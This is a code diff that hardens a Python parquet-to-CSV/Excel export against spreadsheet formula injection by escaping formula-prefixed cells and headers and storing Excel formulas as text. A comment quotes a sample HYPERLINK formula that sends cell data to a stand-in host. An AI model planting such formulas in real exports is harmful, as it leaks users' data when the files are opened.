@@ -12,6 +12,85 @@ from minio.error import S3Error
 
 from utils.minio import client
 
+# Cell values starting with any of these are interpreted as formulas by
+# Excel/Sheets/LibreOffice when a CSV is opened. A cell such as
+# `=HYPERLINK("http://x/?"&A1,"click")` executes on open. Prefixing with a
+# single quote keeps the cell text (and thus visible) without changing the
+# value being exported. The source rows come from whoever filled the data
+# product, so every CSV export runs through this. Leading blanks do
+# not protect a cell (spreadsheets trim them on import), so the check also
+# looks past any whitespace.
+CSV_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+
+
+def sanitize_csv_cell(value):
+    if isinstance(value, str) and (
+        value.startswith(CSV_FORMULA_PREFIXES) or value.lstrip().startswith(CSV_FORMULA_PREFIXES)
+    ):
+        return "'" + value
+    return value
+
+
+def _text_column(series):
+    """Whether a column holds text a spreadsheet would read as a formula."""
+    dtype = series.dtype
+    return (
+        pd.api.types.is_object_dtype(dtype)
+        or isinstance(dtype, pd.CategoricalDtype)
+        or pd.api.types.is_string_dtype(dtype)
+    )
+
+
+def _unique_names(names):
+    """``names`` with any repeat made distinct by a numbered suffix, in order.
+
+    Sanitising can make two headers equal ("=1" and "'=1"), and a reader of
+    the file could not tell the two apart.
+    """
+    seen = {}
+    unique = []
+    for name in names:
+        candidate = name
+        while candidate in seen:
+            seen[name] += 1
+            candidate = f"{name} ({seen[name]})"
+        seen.setdefault(name, 1)
+        seen[candidate] = seen.get(candidate, 1)
+        unique.append(candidate)
+    return unique
+
+
+def sanitize_dataframe_for_csv(df):
+    """Copy of ``df`` with formula-injection-prone string cells neutralized.
+
+    Text columns are touched (object, string and categorical dtypes); a
+    numeric column's values are written as plain digits regardless of sign,
+    so a legitimate negative number never needs escaping. The header row is a
+    row of the file too, so column names get the same treatment.
+    """
+    sanitized = df.copy()
+    for col in sanitized.columns:
+        if _text_column(sanitized[col]):
+            sanitized[col] = sanitized[col].astype(object).map(sanitize_csv_cell)
+    sanitized.columns = _unique_names([sanitize_csv_cell(col) for col in sanitized.columns])
+    return sanitized
+
+
+def _formulas_as_text(writer):
+    """Store every formula cell of the workbook as plain text.
+
+    A workbook has no CSV-style prefix problem: openpyxl turns only a string
+    that starts with "=" into a formula, and every other value is written with
+    its own type. Nothing in an export is meant to be a formula, so each such
+    cell (header or value) becomes a text cell with the exact source text,
+    without the quote the CSV needs.
+    """
+    for sheet in writer.sheets.values():
+        for row in sheet.iter_rows():
+            for cell in row:
+                if cell.data_type == "f":
+                    cell.data_type = "s"
+
 
 def get_file_from_minio(dp_owner_id, dp_name):
     try:
@@ -31,7 +110,7 @@ def convert_parquet_to_format(parquet_data, output_format):
 
     if output_format == "csv":
         output = io.StringIO()
-        df.to_csv(output, index=False)
+        sanitize_dataframe_for_csv(df).to_csv(output, index=False)
         return output.getvalue().encode(), "text/csv"
     elif output_format == "excel":
         df_excel = df.copy()
@@ -89,6 +168,7 @@ def convert_parquet_to_format(parquet_data, output_format):
         try:
             with pd.ExcelWriter(output, engine="openpyxl") as writer:
                 df_excel.to_excel(writer, index=False)
+                _formulas_as_text(writer)
         except ValueError as e:
             if "timezone" in str(e).lower():
                 for col in df_excel.columns:
@@ -97,6 +177,7 @@ def convert_parquet_to_format(parquet_data, output_format):
                 output = io.BytesIO()
                 with pd.ExcelWriter(output, engine="openpyxl") as writer:
                     df_excel.to_excel(writer, index=False)
+                    _formulas_as_text(writer)
             else:
                 raise e
 
